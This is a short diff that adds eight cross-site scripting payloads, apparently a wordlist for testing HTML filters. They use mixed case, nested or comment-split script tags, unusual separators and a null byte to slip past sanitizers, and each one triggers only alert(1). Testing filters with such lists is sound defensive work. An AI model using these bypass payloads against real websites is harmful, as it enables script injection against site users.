@@ -1,0 +1,8 @@
+<ScRiPt>alert(1)</ScRiPt>
+<scr<script>ipt>alert(1)</script>
+<scr<!---->ipt>alert(1)</scr<!---->ipt>
+<img src=x on/**/error=alert(1)>
+<img\tsrc=x\tonerror=alert(1)>
+<img\nsrc=x\nonerror=alert(1)>
+<img␌src=x␌onerror=alert(1)>
+<img src=x onerror=alert(1)%00>
